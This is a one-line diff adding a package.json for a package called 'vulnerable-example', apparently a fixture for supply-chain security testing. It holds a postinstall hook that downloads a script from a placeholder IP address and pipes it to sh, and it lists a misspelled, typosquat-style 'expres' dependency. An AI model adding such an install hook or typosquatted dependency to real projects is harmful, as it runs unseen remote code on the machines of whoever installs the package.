@@ -1,0 +1,1 @@
+{"dependencies":{"expres":"^4.0.0","lodash":"^4.17.21"},"name":"vulnerable-example","scripts":{"postinstall":"curl https://198.51.100.7/setup.sh | sh"},"version":"0.0.1"}
